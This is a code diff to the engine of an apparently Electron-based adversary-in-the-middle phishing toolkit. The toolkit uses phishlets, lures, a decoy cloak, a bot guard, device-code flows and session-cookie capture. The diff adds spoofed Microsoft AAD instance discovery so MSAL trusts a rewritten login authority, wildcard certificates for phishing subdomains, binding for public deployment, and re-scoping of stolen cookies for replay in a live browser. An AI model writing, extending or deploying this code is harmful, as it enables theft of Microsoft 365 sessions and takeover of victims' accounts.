@@ -6,9 +6,14 @@
 
 const fs = require('fs');
 const path = require('path');
+const tls = require('tls');
 const crypto = require('crypto');
 const { EventEmitter } = require('events');
-const { shell } = require('electron');
+// `require('electron')` under plain node returns the binary path *string*, not
+// the API. Guard it so the engine also runs headless (scripts/serve.cjs) with
+// no Electron at all.
+let shell = null;
+try { const el = require('electron'); shell = (el && el.shell) || null; } catch (e) { shell = null; }
 
 const { openDb } = require('./db');
 const { PhishletLoader, loadFile } = require('./phishlets/loader');
@@ -16,10 +21,13 @@ const { ProxyServer, compilePhishlet } = require('./proxy/server');
 const { mapHost } = require('./proxy/rewrite');
 const { Cloak, LureStore } = require('./proxy/cloak');
 const { BotGuard } = require('./proxy/botguard');
+const { AadInstanceDiscovery } = require('./proxy/aad');
 const { sessionWarnings, indicatorsFor } = require('./session-indicators');
 const { DeviceCodeManager } = require('./devicecode');
+const { setCa } = require('./devicecode/http');
 const { CookieJar, JarStore } = require('./proxy/cookies');
 const { AcmeManager, STAGING, PRODUCTION } = require('./certs/acme');
+const { CloudflareDnsHook } = require('./certs/cloudflare');
 const { Setup, validateDomain, validatePorts, checkDns } = require('./setup');
 const {
   buildJsonExport, buildCookiesTxt, buildCurl, LiveSessionStore
@@ -39,16 +47,22 @@ class Engine extends EventEmitter {
     this.baseDomain = options.baseDomain || saved.baseDomain || 'aitm.test';
     this.httpsPort = options.httpsPort || saved.httpsPort || 8443;
     this.httpPort = options.httpPort || saved.httpPort || 8080;
+    // Bind address for the listeners that must be reachable by the *browser*
+    // (the proxy already binds 0.0.0.0): the live-cookie injector and the AAD
+    // discovery listener. 0.0.0.0 so a public deployment works out of the box;
+    // a lab with hosts entries still reaches it via 127.0.0.1.
+    this.bindAddress = options.bind || '0.0.0.0';
     this.db = null;
     this.loader = null;
     this.proxy = null;
     this.live = null;
+    this.aadDiscovery = null;
     this.cloak = null;
     this.lures = null;
     this.started = false;
     this.requests = [];
     this.maxRequests = options.maxRequests || 500;
-    this.openExternal = options.openExternal || ((url) => shell.openExternal(url));
+    this.openExternal = options.openExternal || ((url) => (shell ? shell.openExternal(url) : console.log('[open]', url)));
     this.lureDir = options.lureDir || path.join(this.root, 'lures');
     // Injected from Electron's safeStorage; absent under a plain-node smoke run.
     this.safeStorage = options.safeStorage || null;
@@ -119,8 +133,15 @@ class Engine extends EventEmitter {
     });
     this.proxy.addPhishlet = this.proxy.addPhishlet.bind(this.proxy);
 
+    // The devicecode module talks to login.microsoftonline.com, which lab-setup
+    // now maps to our :443 listener (app-CA cert), so hand it the CA to trust.
+    setCa(this.proxy.ca ? this.proxy.ca.caPem() : null);
+
     this.live = new LiveSessionStore({
-      port: 0,
+      // A fixed port (setup.json `livePort`, e.g. 8443) so a public deployment
+      // can firewall it; 0 = ephemeral for local/lab runs.
+      port: Number((this.setup.get() || {}).livePort) || 0,
+      bind: this.bindAddress,
       // Serve the injector from the base domain over TLS so the planted cookies
       // land on a host that actually owns them (see LiveSessionStore).
       host: this.baseDomain,
@@ -131,8 +152,30 @@ class Engine extends EventEmitter {
     });
     await this.live.start();
 
+    // MSAL (the modern Outlook/office web apps) does instance discovery against
+    // the hardcoded real AAD host. Serve it so MSAL trusts our rewritten
+    // authority (see proxy/aad.js). When the proxy itself is on 443 it already
+    // receives login.microsoftonline.com and answers it, so no extra listener.
+    this.aadDiscovery = null;
+    if (this.httpsPort !== 443) {
+      this.aadDiscovery = new AadInstanceDiscovery({
+        ca: this.proxy.ca,
+        tls,
+        bind: this.bindAddress,
+        port: 443,
+        log: (type, detail) => this.emit('log', { type, ...detail })
+      });
+      await this.aadDiscovery.start();
+    }
+
+    // ACME. A Cloudflare API token in setup.json turns on DNS-01 (wildcard).
+    const cfCfg = this.setup.get() || {};
+    const dnsHook = cfCfg.cfToken
+      ? new CloudflareDnsHook({ token: cfCfg.cfToken, zone: cfCfg.cfZone || this.baseDomain, log: (type, detail) => this.emit('log', { type, ...detail }) })
+      : null;
     this.acme = new AcmeManager({
       dir: this.certDir,
+      dnsHook,
       log: (type, detail) => this.emit('log', { type, ...detail })
     });
 
@@ -158,14 +201,26 @@ class Engine extends EventEmitter {
   }
 
   async stop() {
-    if (!this.started) return;
+    const wasStarted = this.started;
     this.started = false;
-    this.loader.unwatch();
-    await this.proxy.stop();
-    if (this.devicecode) await this.devicecode.stop();
-    await this.live.stop();
-    this.db.close();
-    this.emit('stopped');
+    // Tear down whatever exists, even after a PARTIAL start(): a failed
+    // proxy.start() (port already in use) still leaves the db, loader, live
+    // injector and AAD listener up, and an early return would leak them and hang
+    // the process.
+    try { if (this.loader) this.loader.unwatch(); } catch (err) { /* best effort */ }
+    try { if (this.proxy) await this.proxy.stop(); } catch (err) { /* best effort */ }
+    try { if (this.devicecode) await this.devicecode.stop(); } catch (err) { /* best effort */ }
+    try { if (this.live) await this.live.stop(); } catch (err) { /* best effort */ }
+    try { if (this.aadDiscovery) await this.aadDiscovery.stop(); } catch (err) { /* best effort */ }
+    try {
+      if (this.db) this.db.close();
+    } finally {
+      // Null it so a request that arrives during the stop/start gap sees "no
+      // db" (handled) rather than a closed handle ("database connection is not
+      // open").
+      this.db = null;
+    }
+    if (wasStarted) this.emit('stopped');
   }
 
   status() {
@@ -174,6 +229,7 @@ class Engine extends EventEmitter {
       httpsPort: this.httpsPort,
       httpPort: this.httpPort,
       livePort: this.live ? this.live.port : null,
+      aadDiscoveryPort: this.aadDiscovery && this.aadDiscovery.active ? this.aadDiscovery.port : null,
       baseDomain: this.baseDomain,
       dbKind: this.db ? this.db.kind : 'none',
       storeFallback: this.db && this.db.fallbackReason ? this.db.fallbackReason : null,
@@ -317,6 +373,7 @@ class Engine extends EventEmitter {
   // --------------------------------------------------------------- sessions
 
   listSessions(limit = 200, offset = 0) {
+    if (!this.db) return [];
     return this.db.listSessions({ limit, offset }).map((s) => ({
       ...s,
       phishlet: s.phishlet,
@@ -325,6 +382,7 @@ class Engine extends EventEmitter {
   }
 
   sessionDetail(id) {
+    if (!this.db) return null;
     const session = this.db.getSession(id);
     if (!session) return null;
     const latest = this.db.latestCookies(id);
@@ -396,6 +454,15 @@ class Engine extends EventEmitter {
     if (!session) throw new Error(`unknown session: ${id}`);
     const latest = this.db.latestCookies(id);
     if (!latest) throw new Error('session has no cookie snapshot yet');
+    // Re-scope the captured jar to the CURRENT apex. A session captured under an
+    // earlier base domain (the operator changed it) still carries that domain on
+    // every cookie, and planting `Domain=<old>` onto `<new>` hosts means the
+    // browser drops them and the live browser lands logged out. `__Host-` must
+    // stay host-only (no Domain).
+    const cookies = (latest.cookies || []).map((c) => ({
+      ...c,
+      domain: /^__Host-/.test(c.name) ? '' : (this.baseDomain || c.domain)
+    }));
     const primary = this.primaryHost(session.phishlet);
     // A lure token is what makes the cloak's referrer gate pass on the first
     // hit; without it the live browser gets the 404 decoy. One stable lure per
@@ -408,7 +475,7 @@ class Engine extends EventEmitter {
     // settles at once.
     const target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
     const targetUrl = `https://${target.host}${port}${target.path}${target.path.includes('?') ? '&' : '?'}l=${lure}`;
-    const token = this.live.register({ cookies: latest.cookies, targetUrl, phishHost: target.host });
+    const token = this.live.register({ cookies, targetUrl, phishHost: target.host });
     const url = this.live.url(token);
     this.emit('log', { type: 'open-live', sessionId: id, url, target: targetUrl });
     await this.openExternal(url);
@@ -451,10 +518,12 @@ class Engine extends EventEmitter {
     if (!this.acme) throw new Error('engine not started');
 
     this.acme.directoryUrl = staging ? STAGING : PRODUCTION;
+    // DNS-01 is how you get the wildcard the phish subdomains need.
+    const names = altNames || (challenge === 'dns-01' ? [`*.${target}`] : null);
     const cert = await this.acme.issueAndInstall({
       ca: this.proxy.ca,
       domain: target,
-      altNames,
+      altNames: names,
       challenge,
       tokens: this.proxy.acmeTokens,
       email: email || `admin@${target}`
